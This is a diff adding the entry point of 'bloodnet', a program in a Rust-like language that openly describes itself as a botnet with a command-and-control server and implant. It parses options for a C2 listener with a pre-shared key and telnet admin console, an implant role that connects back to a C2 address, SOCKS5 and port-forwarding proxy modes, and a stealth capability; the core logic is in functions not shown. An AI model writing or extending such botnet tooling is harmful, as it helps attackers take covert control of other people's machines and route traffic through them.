@@ -1,0 +1,101 @@
+namespace botnet;
+
+fn flag(args: Vec<str>, name: str) -> Option<str> {
+    for i in 0..args.len() {
+        if args[i] == name && i + 1u64 < args.len() { return .Some(args[i + 1u64].clone()) }
+    }
+    .None
+}
+
+fn parse_psk(text: str) -> Option<[u8; 32]> {
+    if text.len() != 64u64 { return .None }
+    let out: [u8; 32] = [0u8; 32]
+    let n: u64 = try { std.enc.hex_decode(text, mut out)? } catch { std.Malformed { .. } => return .None }
+    if n != 32u64 { return .None }
+    .Some(out)
+}
+
+fn cli_usage() -> str {
+    "bloodnet - a Blood botnet (C2 server + implant)\nusage:\n  bloodnet server --listen <ip:port> --psk <64 hex> [--admin <ip:port> --password <pw>]\n                 start the C2 (default 127.0.0.1:4444); optional telnet admin console\n  bloodnet bot --c2 <ip:port> [--id <id>] --psk <64 hex>\n                 start an implant (BLOODNET_PSK is used when --psk is omitted)\n"
+}
+
+pub fn main() -> u8 needs { std.sys.Host } {
+    let args = std.os.args()
+    provide { std.os.Libc, stealth.StealthSys } {
+    if args.len() < 1u64 {
+        std.sys.Stdio.eprintln(cli_usage())
+        return 2
+    }
+    let role = args[0].clone()
+    match role {
+        "server" => {
+            let listen = flag(args, "--listen") ?? "127.0.0.1:4444"
+            let admin = flag(args, "--admin") ?? ""
+            let password = flag(args, "--password") ?? (std.sys.Env.var("BLOODNET_ADMIN_PASSWORD") ?? "")
+            let psk_text = flag(args, "--psk") ?? (std.sys.Env.var("BLOODNET_PSK") ?? "")
+            let psk = match parse_psk(psk_text) {
+                .Some(k) => k,
+                .None => {
+                    std.sys.Stdio.eprintln("bloodnet server: --psk <64 hex chars> (or BLOODNET_PSK) is required")
+                    return 2
+                }
+            }
+            run_server(listen, admin, password, psk)
+        }
+        "bot" => {
+            let c2 = flag(args, "--c2") ?? ""
+            let id = flag(args, "--id") ?? (std.sys.Env.hostname() ?? "bot")
+            if c2.len() == 0 {
+                std.sys.Stdio.eprintln("bloodnet bot: --c2 <ip:port> is required")
+                return 2
+            }
+            let psk_text = flag(args, "--psk") ?? (std.sys.Env.var("BLOODNET_PSK") ?? "")
+            let psk = match parse_psk(psk_text) {
+                .Some(k) => k,
+                .None => {
+                    std.sys.Stdio.eprintln("bloodnet bot: --psk <64 hex chars> (or BLOODNET_PSK) is required")
+                    return 2
+                }
+            }
+            run_bot(c2, id, psk)
+        }
+        "proxy" => {
+            let sub = if args.len() > 1u64 { args[1].clone() } else { "" }
+            let listen_text = if args.len() > 2u64 { args[2].clone() } else { "" }
+            let target_text = if args.len() > 3u64 { args[3].clone() } else { "" }
+            let laddr = try { parse_addr(listen_text)? } catch {
+                std.Malformed { .. } => {
+                    std.sys.Stdio.eprintln("bloodnet proxy: bad listen address: $listen_text")
+                    return 2
+                }
+            }
+            match sub {
+                "socks5" => {
+                    let served: u64 = try { proxy.socks5_serve(laddr)? } catch { std.sys.IoError { .. } => 0u64 }
+                    let _ = served
+                    0
+                }
+                "forward" => {
+                    let taddr = try { parse_addr(target_text)? } catch {
+                        std.Malformed { .. } => {
+                            std.sys.Stdio.eprintln("bloodnet proxy forward: bad target address: $target_text")
+                            return 2
+                        }
+                    }
+                    let served: u64 = try { proxy.forward(laddr, taddr)? } catch { std.sys.IoError { .. } => 0u64 }
+                    let _ = served
+                    0
+                }
+                _ => {
+                    std.sys.Stdio.eprintln("usage: bloodnet proxy socks5 <listen ip:port> | bloodnet proxy forward <listen ip:port> <target ip:port>")
+                    2
+                }
+            }
+        }
+        _ => {
+            std.sys.Stdio.eprintln(cli_usage())
+            2
+        }
+    }
+    }
+}
